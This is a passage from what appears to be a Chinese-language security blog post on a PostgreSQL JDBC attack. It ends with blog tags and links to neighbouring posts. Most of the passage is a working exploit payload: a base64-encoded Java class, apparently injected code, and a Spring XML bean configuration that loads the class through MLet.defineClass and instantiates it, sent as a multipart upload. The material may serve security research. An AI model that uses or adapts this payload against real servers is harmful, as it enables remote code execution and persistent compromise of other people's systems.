EACAAKAP4A/wACATgAAACPAAYABAAAAG8TARi4ARtMKxMBHQS9ABtZAxI0U7YAgSu2ASEEvQAEWQMqU7YAK8ABI8ABI7BMEwEluAEbTSwTAScDvQAbtgCBAQO9AAS2ACtOLbYAPhMBKQS9ABtZAxI0U7YAgS0EvQAEWQMqU7YAK8ABI8ABI7AAAQAAACwALQAIAAEBOgAAAAYAAW0HAAgBOQAAAAQAAQAIAAkBEQESAAIBOAAAAK8ABgAFAAAAegFMEwEluAEbTSwTASsBwAAdtgCBLAHAAS22ACtOLbYAPhMBLwS9ABtZAxMBI1O2AIEtBL0ABFkDKlO2ACvAADRMpwA3ThMBMbgBG00stgEhOgQZBLYAPhMBMwS9ABtZAxMBI1O2AIEZBAS9AARZAypTtgArwAA0TCuwAAEAAgBBAEQACAABAToAAAAbAAL/AEQAAgcBIwcANAABBwAI/QAzBwAbBwAEATkAAAAEAAEACAAJAQIBAwABATgAAABJAAYABAAAACoTATW2ARBMKr68CE0DPh0qvqIAFywdKh0zKx0rvnAzgpFUhAMBp//pLLAAAAABAToAAAANAAL+AA4HASMHASMBGQAIATYABgABATgAAAAuAAIAAQAAAA27AAJZtwE3V6cABEuxAAEAAAAIAAsACAABAToAAAAHAAJLBwAIAAAA</value>
+
+            </list>
+
+        </property>
+
+    </bean>
+
+    <bean id="classLoader" class="javax.management.loading.MLet"/>
+    <bean id="clazz" factory-bean="classLoader" factory-method="defineClass">
+        <constructor-arg ref="decoder"/>
+        <constructor-arg type="int" value="0"/>
+        <constructor-arg type="int" value="5133"/>
+    </bean>
+
+    <bean factory-bean="clazz" factory-method="newInstance"/>
+</beans>
+
+------WebKitFormBoundaryIg9FMRJD9ScjO8dH--
+```
+
+![PostgreSQL-JDBC-Attack](./images/35.webp)
+
+[# JDBC](/tags/JDBC/)
+
+[更新一篇
+**基于SqlServer的SQL注入**](/2025/08/14/%E5%9F%BA%E4%BA%8ESqlServer%E7%9A%84SQL%E6%B3%A8%E5%85%A5/)
+[更早一篇
+**Spring内存马**](/2025/08/06/Spring%E5%86%85%E5%AD%98%E9%A9%AC/)
